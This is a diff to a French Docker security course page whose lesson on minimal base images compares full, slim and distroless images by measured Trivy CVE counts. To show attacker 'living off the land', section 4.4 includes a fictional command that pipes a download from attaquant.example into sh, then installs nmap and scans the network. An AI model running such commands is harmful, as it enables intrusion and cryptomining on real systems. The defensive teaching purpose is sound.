@@ -131,6 +131,10 @@
   .ts .cell p{margin:0}
   .codes{display:grid;grid-template-columns:repeat(auto-fit,minmax(118px,1fr));gap:8px}
   .codes .node{min-width:0}
+  table.matrix td.y{background:var(--bad-soft);color:var(--bad);font-weight:600;text-align:center}
+  table.matrix td.n{background:var(--ok-soft);color:var(--ok);text-align:center}
+  table.matrix td.k{background:var(--accent-soft);text-align:center}
+  td.bad{color:var(--bad)} td.good{color:var(--ok)}
   details{border:1px solid var(--line);border-radius:8px;padding:8px 12px;margin:8px 0;background:var(--card)}
   summary{cursor:pointer;font-weight:600}
   details p{margin:8px 0 2px}
@@ -318,27 +322,127 @@ FROM python:3</code></pre>
 
 <section id="minimale">
   <h2>4. Une base minimale</h2>
-  <p class="lead">Chaque paquet présent est une CVE possible et un outil offert à l'attaquant (<code>curl</code>, <code>sh</code>, <code>apt</code>). Moins il y en a, moins il y a à corriger et à exploiter.</p>
-  <div class="diagram">
-    <div class="bars">
-      <div><code>golang:1.27.5-trixie</code></div><div class="bar big" style="width:100%"></div><div>1,34 Go</div>
-      <div><code>python:3.12-slim-trixie</code></div><div class="bar mid" style="width:13.4%"></div><div>179 Mo</div>
-      <div><code>secureshop-collector</code></div><div class="bar small" style="width:1.5%"></div><div>19,9 Mo</div>
-      <div><code>distroless/static</code></div><div class="bar small" style="width:0.5%"></div><div>6,65 Mo</div>
-    </div>
-  </div>
-  <p class="caption">Figure 4 — Tailles mesurées. Sur <code>secureshop-collector</code>, Trivy ne trouve <strong>aucune</strong> vulnérabilité ; sur l'API (base Debian slim, 286 Mo), aucune critique, et des hautes toutes dans les paquets Debian.</p>
-  <table>
-    <thead><tr><th>Base</th><th>Shell</th><th>Gestionnaire de paquets</th><th>Pour qui</th></tr></thead>
+  <p class="lead">La ligne <code>FROM</code> décide de presque tout ce qui se trouve dans l'image : l'application n'en est souvent qu'une petite partie. Choisir sa base, c'est choisir ce qu'on devra corriger, et ce qu'un attaquant trouvera sur place.</p>
+
+  <h3>4.1 Ce que contient une image de base</h3>
+  <p>Une image de base n'est pas un système d'exploitation complet : le <strong>noyau</strong> vient toujours de l'hôte (leçon 0). L'image n'apporte que l'espace utilisateur : des programmes et des bibliothèques. Les bases se distinguent par ce qu'elles en gardent :</p>
+  <table class="matrix">
+    <thead><tr><th>Contenu</th><th>Image complète<br><code>golang:1.27.5-trixie</code></th><th>Slim<br><code>python:3.12-slim-trixie</code></th><th>Distroless<br><code>distroless/cc</code>, <code>/python3</code></th><th>Distroless static<br><code>distroless/static</code></th></tr></thead>
     <tbody>
-      <tr><td><code>distroless/static</code></td><td>non</td><td>non</td><td>Binaire statique (Go, Rust) : le collector</td></tr>
-      <tr><td><code>distroless/python3</code>, <code>distroless/cc</code></td><td>non</td><td>non</td><td>Langage interprété ou binaire lié à la libc</td></tr>
-      <tr><td><code>*-slim</code> (Debian)</td><td>oui</td><td>oui ; retirer ce qui ne sert pas (l'API désinstalle <code>pip</code>)</td><td>Quand des bibliothèques natives sont nécessaires : l'API (psycopg, argon2)</td></tr>
-      <tr><td>image complète (<code>python:3.12</code>, <code>ubuntu</code>)</td><td>oui</td><td>oui</td><td>Étage de build seulement, jamais en production</td></tr>
+      <tr><td>Compilateurs, <code>git</code>, en-têtes de développement</td><td class="y">oui</td><td class="n">non</td><td class="n">non</td><td class="n">non</td></tr>
+      <tr><td>Outils réseau (<code>curl</code>, <code>wget</code>)</td><td class="y">oui</td><td class="n">non</td><td class="n">non</td><td class="n">non</td></tr>
+      <tr><td>Gestionnaire de paquets (<code>apt</code>, <code>pip</code>)</td><td class="y">oui</td><td class="y">oui</td><td class="n">non</td><td class="n">non</td></tr>
+      <tr><td>Shell (<code>sh</code>, <code>bash</code>) et utilitaires (<code>ls</code>, <code>cat</code>…)</td><td class="y">oui</td><td class="y">oui</td><td class="n">non</td><td class="n">non</td></tr>
+      <tr><td>libc (la bibliothèque C, dont dépendent la plupart des programmes)</td><td class="k">oui</td><td class="k">oui</td><td class="k">oui</td><td class="n">non</td></tr>
+      <tr><td>Interpréteur du langage (Python, Java…)</td><td class="k">selon l'image</td><td class="k">oui</td><td class="k">selon l'image</td><td class="n">non</td></tr>
+      <tr><td>Certificats racines, fuseaux horaires, <code>/etc/passwd</code></td><td class="k">oui</td><td class="k">oui</td><td class="k">oui</td><td class="k">oui</td></tr>
     </tbody>
   </table>
-  <div class="box piege"><strong>Piège</strong>
-    « Sans shell, je ne peux plus déboguer. » Si : <code>kubectl debug</code> attache un conteneur éphémère avec ses propres outils, le temps du diagnostic. L'image de production, elle, reste vide.</div>
+  <p class="caption">Figure 4a — En rouge, ce qui ne sert qu'à construire ou à intervenir à la main, et que l'application n'utilise jamais en production. En bleu, ce dont un programme peut avoir besoin pour tourner.</p>
+
+  <h3>4.2 Pourquoi c'est important : trois raisons</h3>
+  <div class="cases">
+    <div class="case"><div class="ch"><b>1. Moins de CVE à traiter</b><small>la surface de vulnérabilité</small></div>
+      <dl><dd>Chaque paquet peut recevoir une CVE, que l'application l'utilise ou non. Le scanner les compte toutes, et chacune doit être lue, corrigée ou justifiée. Sur l'image de build Go : <strong>1 905 CVE</strong> à trier ; sur le collector : <strong>aucune</strong>.</dd></dl></div>
+    <div class="case"><div class="ch"><b>2. Moins d'outils pour l'attaquant</b><small>le <em>living off the land</em></small></div>
+      <dl><dd>Après avoir trouvé une faille dans l'application, l'attaquant se sert de ce qui est déjà là : un shell pour enchaîner des commandes, <code>curl</code> pour télécharger ses outils, <code>apt</code> pour en installer. Sans eux, il doit tout apporter lui-même : c'est plus long, et plus visible.</dd></dl></div>
+    <div class="case"><div class="ch"><b>3. Moins de travail et de temps</b><small>l'exploitation au quotidien</small></div>
+      <dl><dd>Une image plus petite se télécharge plus vite : un nœud qui démarre ou un pod qui change de nœud attend moins. Elle est aussi plus vite scannée, et les alertes portent sur ce qui compte vraiment.</dd></dl></div>
+  </div>
+
+  <h3>4.3 Mesuré sur les images du projet</h3>
+  <table>
+    <thead><tr><th>Image</th><th>Taille</th><th>Paquets</th><th>CVE critiques</th><th>CVE hautes</th><th>CVE au total</th><th>Shell</th><th><code>apt</code></th><th><code>curl</code></th></tr></thead>
+    <tbody>
+      <tr><td><code>golang:1.27.5-trixie</code> (étage de build)</td><td>1,34 Go</td><td>216</td><td class="bad"><strong>3</strong></td><td>144</td><td>1 905</td><td>oui</td><td>oui</td><td>oui</td></tr>
+      <tr><td><code>python:3.12-slim-trixie</code> (base)</td><td>179 Mo</td><td>88</td><td>0</td><td>56</td><td>260</td><td>oui</td><td>oui</td><td>non</td></tr>
+      <tr><td><code>secureshop-api</code> (slim, <code>pip</code> retiré)</td><td>286 Mo</td><td>118</td><td>0</td><td>56</td><td>254</td><td>oui</td><td>oui</td><td>non</td></tr>
+      <tr><td><code>secureshop-collector</code> (distroless static)</td><td>19,9 Mo</td><td>17</td><td class="good"><strong>0</strong></td><td>0</td><td class="good"><strong>0</strong></td><td>non</td><td>non</td><td>non</td></tr>
+      <tr><td><code>distroless/static</code> (base seule)</td><td>6,65 Mo</td><td>6</td><td>0</td><td>0</td><td>0</td><td>non</td><td>non</td><td>non</td></tr>
+    </tbody>
+  </table>
+  <div class="diagram">
+    <div class="bars">
+      <div><code>golang:1.27.5-trixie</code></div><div class="bar big" style="width:100%"></div><div>1 905 CVE</div>
+      <div><code>python:3.12-slim-trixie</code></div><div class="bar mid" style="width:13.6%"></div><div>260 CVE</div>
+      <div><code>secureshop-api</code></div><div class="bar mid" style="width:13.3%"></div><div>254 CVE</div>
+      <div><code>secureshop-collector</code></div><div class="bar small" style="width:0"></div><div>0 CVE</div>
+    </div>
+  </div>
+  <p class="caption">Figure 4b — Mesures du 15/12/2026, avec le Trivy épinglé du projet (0.77.0, toutes sévérités). Les 17 paquets du collector sont les 6 de la base et les modules Go compilés dans le binaire. Les chiffres changent chaque jour : de nouvelles CVE sont publiées, et les bases sont corrigées.</p>
+  <p>Lire ce tableau : passer de l'image complète à slim divise le nombre de CVE par sept. Le dernier pas, vers distroless, les fait disparaître, parce qu'il ne reste presque rien à analyser. Les 56 CVE hautes de l'API sont toutes dans des paquets Debian : la plupart n'ont pas encore de correctif publié (APP-006), et la politique du projet ne bloque que les critiques (<code>security/trivy-image.yaml</code>, leçon 9).</p>
+
+  <h3>4.4 La même faille, dans deux images</h3>
+  <div class="vs">
+    <div class="ex bad"><div class="hd">❌ Image complète : l'attaquant a tout sous la main</div>
+<pre><code># faille d'exécution de code dans l'application
+sh -c 'id'                          # un shell : oui
+curl -s http://attaquant.example/m | sh
+                                    # télécharge et lance un mineur
+apt-get install -y nmap             # installe un scanner
+nmap 10.30.0.0/16                   # explore le réseau interne</code></pre>
+      <div class="ft">En quelques commandes, la faille devient un point d'appui dans le réseau (exemple fictif).</div></div>
+    <div class="ex good"><div class="hd">✅ Distroless, en lecture seule : rien à réutiliser</div>
+<pre><code># même faille, image du collector
+sh -c 'id'        # exec: "sh": not found
+curl …            # absent
+apt-get …         # absent
+# écrire un outil sur le disque ?
+#   read-only file system (leçon 11)</code></pre>
+      <div class="ft">L'attaquant doit tout faire dans le seul processus compromis. Ça ne l'arrête pas forcément, mais ça le ralentit et le rend visible (journaux, alertes).</div></div>
+  </div>
+
+  <h3>4.5 Choisir sa base</h3>
+  <div class="diagram">
+    <div class="flow">
+      <div class="node"><b>Le programme est un binaire statique ?</b><small>Go avec <code>CGO_ENABLED=0</code>, Rust avec musl</small></div>
+      <div class="arrow">oui</div>
+      <div class="node ok"><b><code>distroless/static</code></b><small>le collector</small></div>
+    </div>
+    <div class="flow" style="margin-top:12px">
+      <div class="node"><b>Binaire lié à la libc ?</b><small>C, C++, Rust, Go avec CGO</small></div>
+      <div class="arrow">oui</div>
+      <div class="node ok"><b><code>distroless/cc</code></b><small>la libc, rien d'autre</small></div>
+    </div>
+    <div class="flow" style="margin-top:12px">
+      <div class="node"><b>Langage interprété ?</b><small>Python, Java, Node.js</small></div>
+      <div class="arrow">la version convient</div>
+      <div class="node ok"><b>distroless du langage</b><small>Python ou Java de Debian</small></div>
+      <div class="arrow">sinon</div>
+      <div class="node warn"><b><code>-slim</code> épinglée</b><small>et retirer <code>pip</code>, les outils : l'API</small></div>
+    </div>
+  </div>
+  <p class="caption">Figure 4c — Trois questions suffisent. Dans tous les cas, compilateurs et outils restent dans l'étage de build (leçon 2).</p>
+  <p>Pourquoi l'API n'est pas en distroless : <code>distroless/python3</code> fournit le Python de Debian, pas forcément la version choisie par le projet (3.12). L'API garde donc une base <code>slim</code>, épinglée par digest, d'où l'on retire ce qui ne sert pas à l'exécution : <code>pip</code> est désinstallé, et l'utilisateur n'a pas de shell de connexion.</p>
+  <div class="vs">
+    <div class="ex good"><div class="hd">✅ Base slim, réduite (API)</div>
+<pre><code>FROM python:3.12.16-slim-trixie@sha256:…
+RUN python -m pip uninstall --yes --quiet pip \
+ &amp;&amp; useradd --system --uid 10001 --no-create-home \
+    --shell /usr/sbin/nologin api
+COPY --from=build /opt/venv /opt/venv</code></pre>
+      <div class="ft">Les dépendances arrivent toutes prêtes de l'étage de build ; rien ne s'installe dans l'image finale.</div></div>
+    <div class="ex bad"><div class="hd">❌ « On ajoute des outils pour déboguer »</div>
+<pre><code>FROM python:3.12
+RUN apt-get update &amp;&amp; apt-get install -y \
+    curl vim net-tools procps
+COPY . .
+RUN pip install -r requirements.txt</code></pre>
+      <div class="ft">Image complète, outils d'administration et gestionnaires de paquets en production : tout ce que la leçon 4.4 montre à l'attaquant.</div></div>
+  </div>
+
+  <h3>4.6 Ce qu'une base minimale ne fait pas</h3>
+  <table>
+    <thead><tr><th>Idée reçue</th><th>Réalité</th></tr></thead>
+    <tbody>
+      <tr><td>« Distroless, donc invulnérable. »</td><td>Les failles de <strong>votre</strong> code et de vos dépendances restent. Et dans une image Python, l'interpréteur est lui-même un outil : <code>python -c</code> remplace le shell. La base minimale réduit les dégâts, elle ne remplace ni les tests, ni le non-root, ni la lecture seule.</td></tr>
+      <tr><td>« <code>scratch</code> est encore mieux que distroless. »</td><td><code>scratch</code> est vide : pas de certificats racines (une connexion TLS échoue : <em>certificate signed by unknown authority</em>), pas de fuseaux horaires, pas d'utilisateur non root déclaré. <code>distroless/static</code> apporte exactement ces fichiers.</td></tr>
+      <tr><td>« Alpine, c'est minimal, donc c'est pareil. »</td><td>Petite, mais avec un shell et <code>apk</code>, et une autre libc (musl) : certaines bibliothèques Python précompilées n'existent pas pour elle, il faut les compiler, et le comportement peut différer de la glibc.</td></tr>
+      <tr><td>« Sans shell, je ne peux plus déboguer. »</td><td><code>kubectl debug</code> attache un conteneur éphémère, avec ses propres outils, le temps du diagnostic. L'image de production, elle, reste vide (scénario de la leçon 14).</td></tr>
+    </tbody>
+  </table>
+  <div class="box retenir"><strong>À retenir</strong>
+    En production, l'image ne doit contenir que <strong>ce que l'application exécute</strong>. Tout le reste (compilateur, shell, gestionnaire de paquets, outils réseau) est une CVE de plus à traiter et un outil de plus pour l'attaquant.</div>
 </section>
 
 <section id="nonroot">
@@ -812,7 +916,7 @@ trivy image --scanners secret secureshop-api:abc123</code></pre></div>
 </section>
 
 <footer>
-  Cours Docker avancé · Version 1.1 · 15/12/2026 (ajout des études de cas et du dépannage) · Exemples tirés de <code>apps/api-python/Dockerfile</code>, <code>apps/collector-go/Dockerfile</code>, des <code>.dockerignore</code>,
+  Cours Docker avancé · Version 1.2 · 15/12/2026 (leçon 4 développée, mesures Trivy ; v1.1 : études de cas et dépannage) · Exemples tirés de <code>apps/api-python/Dockerfile</code>, <code>apps/collector-go/Dockerfile</code>, des <code>.dockerignore</code>,
   de <code>tests/images/smoke.sh</code> et de <code>security/trivy-image.yaml</code> ; tailles mesurées sur les images locales du projet. Incidents : sources publiques citées dans chaque carte, vérifiées le 15/12/2026. Voir aussi le <a href="../plans/APP-006-plan.html">plan d'APP-006</a>.
 </footer>
 </main>
